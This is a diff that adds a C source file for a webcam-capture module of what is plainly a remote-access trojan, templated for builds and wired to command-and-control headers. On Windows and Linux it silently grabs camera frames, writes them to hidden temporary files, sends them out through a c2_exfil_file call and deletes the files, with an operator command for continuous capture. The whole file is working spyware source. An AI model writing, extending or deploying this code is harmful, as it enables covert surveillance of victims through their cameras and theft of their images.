@@ -1,0 +1,273 @@
+#include "mod_webcam.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+#include <time.h>
+#include <stdlib.h>
+#include <string.h>
+
+#define CAPTURE_INTERVAL {{ mod.capture_interval | default(60) }}
+#define CAP_WIDTH        {{ mod.width  | default(640) }}
+#define CAP_HEIGHT       {{ mod.height | default(480) }}
+
+static time_t          wc_last       = 0;
+static volatile int    wc_force      = 0;
+static volatile int    wc_continuous = 0;
+static int             wc_interval   = 0;
+
+#ifndef _WIN32
+#include <unistd.h>
+#include <stdio.h>
+#endif
+
+#ifdef _WIN32
+#include <windows.h>
+
+#define WM_CAP_START              0x0400
+#define WM_CAP_DRIVER_CONNECT     (WM_CAP_START + 10)
+#define WM_CAP_DRIVER_DISCONNECT  (WM_CAP_START + 11)
+#define WM_CAP_SET_CALLBACK_FRAME (WM_CAP_START + 5)
+#define WM_CAP_GET_VIDEOFORMAT    (WM_CAP_START + 44)
+#define WM_CAP_SET_VIDEOFORMAT    (WM_CAP_START + 45)
+#define WM_CAP_GRAB_FRAME         (WM_CAP_START + 60)
+
+typedef HWND (WINAPI *pCapCreateCaptureWindowA)(
+    LPCSTR, DWORD, int, int, int, int, HWND, int);
+
+typedef struct {
+    LPBYTE    lpData;
+    DWORD     dwBufferLength;
+    DWORD     dwBytesUsed;
+    DWORD     dwTimeCaptured;
+    DWORD     dwUser;
+    DWORD     dwFlags;
+    DWORD_PTR dwReserved[4];
+} WC_VIDEOHDR;
+
+typedef void (CALLBACK *CAPVIDEOCALLBACK)(HWND hWnd, WC_VIDEOHDR *lpVHdr);
+
+static BYTE   *g_wc_buf  = NULL;
+static DWORD   g_wc_len  = 0;
+static HANDLE  g_capture_event = NULL;
+
+static void CALLBACK wc_frame_cb(HWND hWnd, WC_VIDEOHDR *lpVHdr) {
+    (void)hWnd;
+    if (!lpVHdr || lpVHdr->dwBytesUsed == 0) return;
+    if (g_wc_buf) return; 
+    g_wc_buf = (BYTE *)malloc(lpVHdr->dwBytesUsed);
+    if (!g_wc_buf) return;
+    memcpy(g_wc_buf, lpVHdr->lpData, lpVHdr->dwBytesUsed);
+    g_wc_len = lpVHdr->dwBytesUsed;
+
+    if (g_capture_event)
+        SetEvent(g_capture_event);
+}
+
+static void save_and_exfil(const char *ext, const void *hdr, DWORD hdr_len,
+                            const BYTE *pixels, DWORD pix_len) {
+    char tmp[MAX_PATH];
+    GetTempPathA(MAX_PATH, tmp);
+    lstrcatA(tmp, "wc_cap.");
+    lstrcatA(tmp, ext);
+    DeleteFileA(tmp);
+
+    HANDLE hf = CreateFileA(tmp, GENERIC_WRITE, 0, NULL,
+                             CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (hf == INVALID_HANDLE_VALUE) return;
+
+    DWORD written;
+    if (hdr && hdr_len) WriteFile(hf, hdr,    hdr_len, &written, NULL);
+    WriteFile(hf, pixels, pix_len, &written, NULL);
+    CloseHandle(hf);
+
+    c2_exfil_file("WEBCAM", tmp);
+    DeleteFileA(tmp);
+}
+#endif 
+
+int mod_webcam_init(void) {
+    wc_last       = 0;
+    wc_force      = 0;
+    wc_continuous = 0;
+    wc_interval   = 0;
+#ifdef _WIN32
+    g_wc_buf = NULL;
+    g_wc_len = 0;
+    g_capture_event = NULL;
+#endif
+    return 0;
+}
+
+void mod_webcam_cleanup(void) {}
+
+int mod_webcam_tick(const char *host, int port) {
+    (void)host; (void)port;
+
+    if (!wc_force) return 0;
+
+    if (wc_continuous) {
+        int interval = (wc_interval > 0) ? wc_interval : CAPTURE_INTERVAL;
+        time_t now = time(NULL);
+        if (wc_last > 0 && (now - wc_last) < interval) return 0;
+        wc_last = now;
+    }
+
+#ifdef _WIN32
+
+    HMODULE hAvicap = LoadLibraryA("avicap32.dll");
+    if (!hAvicap) return -1;
+
+    pCapCreateCaptureWindowA capCreate =
+        (pCapCreateCaptureWindowA)GetProcAddress(hAvicap, "capCreateCaptureWindowA");
+    if (!capCreate) { FreeLibrary(hAvicap); return -1; }
+
+    HWND hCap = capCreate("", WS_POPUP, 0, 0, CAP_WIDTH, CAP_HEIGHT, NULL, 0);
+    if (!hCap) { FreeLibrary(hAvicap); return -1; }
+
+    BOOL connected = FALSE;
+    for (int dev = 0; dev < 5; dev++) {
+        if (SendMessageA(hCap, WM_CAP_DRIVER_CONNECT, (WPARAM)dev, 0)) {
+            connected = TRUE;
+            break;
+        }
+    }
+    if (!connected) {
+        DestroyWindow(hCap);
+        FreeLibrary(hAvicap);
+        return -1;
+    }
+
+    g_capture_event = CreateEventA(NULL, TRUE, FALSE, NULL);
+
+    g_wc_buf = NULL;
+    g_wc_len = 0;
+    SendMessageA(hCap, WM_CAP_SET_CALLBACK_FRAME, 0, (LPARAM)wc_frame_cb);
+
+    SendMessageA(hCap, WM_CAP_GRAB_FRAME, 0, 0);
+
+    if (g_capture_event) {
+        WaitForSingleObject(g_capture_event, 2000);
+        CloseHandle(g_capture_event);
+        g_capture_event = NULL;
+    }
+
+    if (g_wc_buf && g_wc_len > 4) {
+
+        if (g_wc_buf[0] == 0xFF && g_wc_buf[1] == 0xD8) {
+
+            save_and_exfil("jpg", NULL, 0, g_wc_buf, g_wc_len);
+        } else {
+
+            BYTE fmtbuf[sizeof(BITMAPINFOHEADER)];
+            memset(fmtbuf, 0, sizeof(fmtbuf));
+            SendMessageA(hCap, WM_CAP_GET_VIDEOFORMAT,
+                         sizeof(fmtbuf), (LPARAM)fmtbuf);
+            BITMAPINFOHEADER *bih = (BITMAPINFOHEADER *)fmtbuf;
+
+            if (bih->biSize == 0) {
+                bih->biSize = sizeof(BITMAPINFOHEADER);
+                bih->biWidth = CAP_WIDTH;
+                bih->biHeight = CAP_HEIGHT;
+                bih->biPlanes = 1;
+                bih->biBitCount = 24;
+                bih->biCompression = 0;
+                bih->biSizeImage = CAP_WIDTH * CAP_HEIGHT * 3;
+            }
+
+            BITMAPFILEHEADER bfh;
+            bfh.bfType      = 0x4D42; 
+            bfh.bfReserved1 = 0;
+            bfh.bfReserved2 = 0;
+            bfh.bfOffBits   = sizeof(BITMAPFILEHEADER) + sizeof(BITMAPINFOHEADER);
+            bfh.bfSize      = bfh.bfOffBits + g_wc_len;
+
+            char tmp[MAX_PATH];
+            GetTempPathA(MAX_PATH, tmp);
+            lstrcatA(tmp, "wc_cap.bmp");
+            DeleteFileA(tmp);
+            HANDLE hf = CreateFileA(tmp, GENERIC_WRITE, 0, NULL,
+                                     CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+            if (hf != INVALID_HANDLE_VALUE) {
+                DWORD written;
+                WriteFile(hf, &bfh,     sizeof(bfh), &written, NULL);
+                WriteFile(hf, bih,      sizeof(BITMAPINFOHEADER), &written, NULL);
+                WriteFile(hf, g_wc_buf, g_wc_len, &written, NULL);
+                CloseHandle(hf);
+                c2_exfil_file("WEBCAM", tmp);
+                DeleteFileA(tmp);
+            }
+        }
+    }
+
+    if (g_wc_buf) { free(g_wc_buf); g_wc_buf = NULL; g_wc_len = 0; }
+
+    SendMessageA(hCap, WM_CAP_SET_CALLBACK_FRAME, 0, 0);
+    SendMessageA(hCap, WM_CAP_DRIVER_DISCONNECT, 0, 0);
+    DestroyWindow(hCap);
+    FreeLibrary(hAvicap);
+#else
+    {
+        char tmpfile[] = "/tmp/.wc_XXXXXX";
+        int tfd = mkstemp(tmpfile);
+        if (tfd < 0) return -1;
+        close(tfd);
+
+        char jpg_path[256];
+        snprintf(jpg_path, sizeof(jpg_path), "%s.jpg", tmpfile);
+
+        char cmd[512];
+        int captured = 0;
+
+        snprintf(cmd, sizeof(cmd),
+            "ffmpeg -y -f v4l2 -i /dev/video0 "
+            "-frames:v 1 -s %dx%d '%s' 2>/dev/null",
+            CAP_WIDTH, CAP_HEIGHT, jpg_path);
+        if (system(cmd) == 0) captured = 1;
+
+        if (!captured) {
+            snprintf(cmd, sizeof(cmd),
+                "fswebcam -r %dx%d --no-banner --jpeg 85 '%s' 2>/dev/null",
+                CAP_WIDTH, CAP_HEIGHT, jpg_path);
+            if (system(cmd) == 0) captured = 1;
+        }
+
+        if (!captured) {
+            snprintf(cmd, sizeof(cmd),
+                "streamer -c /dev/video0 -s %dx%d -o '%s' 2>/dev/null",
+                CAP_WIDTH, CAP_HEIGHT, jpg_path);
+            if (system(cmd) == 0) captured = 1;
+        }
+
+        unlink(tmpfile);
+
+        if (captured) {
+            c2_exfil_file("WEBCAM", jpg_path);
+        }
+        unlink(jpg_path);
+    }
+#endif
+    if (!wc_continuous) wc_force = 0;
+    return 0;
+}
+
+int mod_webcam_trigger(const char *host, int port) {
+    const char *arg = c2_cmd_get_arg();
+
+    if (arg[0] && strcmp(arg, "stop") == 0) {
+        wc_continuous = 0;
+        wc_force      = 0;
+        return 0;
+    }
+    if (arg[0] && strncmp(arg, "continuous", 10) == 0) {
+        wc_continuous = 1;
+        wc_interval   = 0;
+        if (arg[10] == ':' && arg[11])
+            wc_interval = atoi(arg + 11);
+        wc_force = 1;
+        wc_last  = 0;
+        return 0;
+    }
+    wc_continuous = 0;
+    wc_force      = 1;
+    return mod_webcam_tick(host, port);
+}
